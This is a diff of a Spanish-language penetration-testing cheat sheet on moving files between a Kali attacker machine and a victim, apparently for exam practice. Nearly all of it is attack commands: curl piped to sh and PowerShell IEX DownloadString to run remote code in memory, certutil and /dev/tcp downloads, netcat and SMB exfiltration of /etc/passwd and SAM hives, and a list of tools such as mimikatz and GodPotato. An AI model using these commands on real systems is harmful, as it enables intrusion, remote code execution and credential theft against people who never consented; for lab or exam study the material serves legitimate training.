@@ -1,37 +1,41 @@
 # Comandos — Transferencia de archivos
 
-> Variables: `$LHOST` (tu Kali), `$IP` (víctima). Monta el servidor en tu Kali desde la carpeta con los archivos.
+> Mover herramientas a la víctima y loot de vuelta. Variables: `$LHOST` (tu Kali), `$IP` (víctima).
 
-## Servidor en Kali
+## 🧭 Ruta rápida
 
-```bash
-# HTTP (lo más usado)
-python3 -m http.server 80
-# SMB (útil para Windows)
-impacket-smbserver share $(pwd) -smb2support
-impacket-smbserver share $(pwd) -smb2support -user u -password p   # con auth
-# FTP
-python3 -m pyftpdlib -p 21 -w
-# Netcat (receptor)
-nc -lvnp 4444 > fichero
-```
+1. Monta un servidor en Kali (normalmente **HTTP**; **SMB** para Windows). (sección 0)
+2. **Descarga en la víctima** con la herramienta que tenga: Linux `wget`/`curl`; Windows `certutil`/`IWR`/`curl.exe`. (secciones 1-2)
+3. Si no hay herramientas de descarga → `/dev/tcp` (Linux) o copia por **SMB**. (secciones 1-2)
+4. **Sube loot a Kali** con `nc`, `scp` o el share SMB. (sección 3)
+5. ¿Compilar un exploit? → mingw (Windows) o gcc en máquina del mismo tipo. (sección 5)
+- **Recuerda (examen):** borra del objetivo lo que descargues y baja solo lo necesario.
 
 ---
 
-## Descargar EN LA VÍCTIMA
+## 0. Servidor en Kali
 
-### Linux
+```bash
+python3 -m http.server 80                                  # HTTP
+impacket-smbserver share $(pwd) -smb2support               # SMB (Windows moderno)
+impacket-smbserver share $(pwd) -smb2support -user u -password p   # SMB con auth
+python3 -m pyftpdlib -p 21 -w                              # FTP con escritura
+nc -lvnp 4444 > fichero                                    # receptor netcat
+```
+
+## 1. Descargar en la víctima — Linux
 
 ```bash
 wget http://$LHOST/linpeas.sh -O /tmp/linpeas.sh
 curl http://$LHOST/linpeas.sh -o /tmp/linpeas.sh
-curl http://$LHOST/x | sh                     # ejecutar sin tocar disco
-# Sin wget/curl
-exec 3<>/dev/tcp/$LHOST/80; echo -e "GET /f HTTP/1.0\r\n\r\n" >&3; cat <&3
-scp user@$LHOST:/ruta/fichero .
+curl http://$LHOST/x | sh                                  # ejecutar sin tocar disco
+# Sin wget/curl (bash puro):
+exec 3<>/dev/tcp/$LHOST/80; echo -e "GET /f HTTP/1.0\r\n\r\n" >&3; cat <&3 > f
+# scp (si hay SSH)
+scp user@$LHOST:/ruta/f .
 ```
 
-### Windows
+## 2. Descargar en la víctima — Windows
 
 ```powershell
 # PowerShell
@@ -40,47 +44,48 @@ powershell -c "(New-Object Net.WebClient).DownloadFile('http://$LHOST/x.exe','C:
 IEX(New-Object Net.WebClient).DownloadString('http://$LHOST/PowerUp.ps1')   # en memoria
 # certutil
 certutil -urlcache -split -f http://$LHOST/x.exe C:\temp\x.exe
-# SMB (desde impacket-smbserver)
-copy \\$LHOST\share\x.exe C:\temp\x.exe
 # curl.exe (Windows 10+)
 curl http://$LHOST/x.exe -o C:\temp\x.exe
+# SMB (desde impacket-smbserver)
+copy \\$LHOST\share\x.exe C:\temp\x.exe
+\\$LHOST\share\winPEASany.exe                              # ejecutar directo desde el share
 ```
 
----
-
-## Subir DESDE LA VÍCTIMA a Kali
+## 3. Subir loot a Kali
 
 ```bash
-# Netcat
-# Kali:  nc -lvnp 4444 > salida
-# Víctima: nc $LHOST 4444 < fichero
-# curl POST a un server que reciba (o usa smbserver y copia al share)
-curl -F 'f=@/etc/passwd' http://$LHOST/      # si tienes un uploader
-# SMB (Windows → Kali)
+# Netcat:  (Kali) nc -lvnp 4444 > salida    (víctima) nc $LHOST 4444 < fichero
+# SMB (Windows → Kali):
 copy C:\loot\sam.save \\$LHOST\share\
+# POST HTTP (con un uploader simple) o scp si hay SSH
+scp fichero user@$LHOST:/ruta/
 ```
 
----
+## 4. Binarios útiles (qué subir y para qué)
 
-## Binarios útiles para subir
-
-| Herramienta | Para | Ruta en Kali |
-|-------------|------|--------------|
+| Herramienta | Para | Dónde en Kali |
+|-------------|------|---------------|
 | `linpeas.sh` / `winPEASany.exe` | enum privesc | `/usr/share/peass/` |
-| `nc.exe` | shells Windows | `/usr/share/windows-resources/binaries/` |
-| `pspy64` | procesos/cron Linux | (github) |
-| `chisel` | túneles | (github) |
-| `PrintSpoofer.exe` / `GodPotato` | token privesc | (github) |
+| `pspy64` | procesos/cron Linux sin privilegios | (github) |
+| `nc.exe` | shells en Windows | `/usr/share/windows-resources/binaries/` |
+| `PrintSpoofer.exe` / `GodPotato` | privesc por token | (github) |
+| `chisel` / `ligolo` agent | túneles/pivoting | (github) |
+| `SharpHound` / `mimikatz` | AD / credenciales | (github) |
 
-## Compilar exploits
+## 5. Compilar exploits
 
 ```bash
 # Windows desde Kali (mingw)
-x86_64-w64-mingw32-gcc exploit.c -o exploit.exe        # 64-bit
-i686-w64-mingw32-gcc exploit.c -o exploit32.exe        # 32-bit
-# Linux
-gcc -o exploit exploit.c                                # compila en una máquina del mismo tipo/arch
-gcc -m32 -o exploit exploit.c                           # 32-bit
+x86_64-w64-mingw32-gcc exploit.c -o exploit.exe            # 64-bit
+i686-w64-mingw32-gcc  exploit.c -o exploit32.exe           # 32-bit
+# Linux (compila en máquina del mismo tipo/arquitectura)
+gcc -o exploit exploit.c
+gcc -m32 -o exploit exploit.c                              # 32-bit
+gcc -pthread dirty.c -o dirty -lcrypt                      # dependencias típicas
 ```
 
-> Recuerda: en el examen, lo que bajes del entorno hay que **borrarlo** al terminar, y solo puedes bajar lo necesario para comprometer la máquina.
+## Qué llevarte
+
+- [ ] Método de transferencia fiable en ambos sentidos.
+- [ ] Herramientas de enum/privesc en la víctima (en un dir escribible: `/tmp`, `C:\temp`).
+- [ ] Loot recuperado a Kali y organizado en `loot/`.
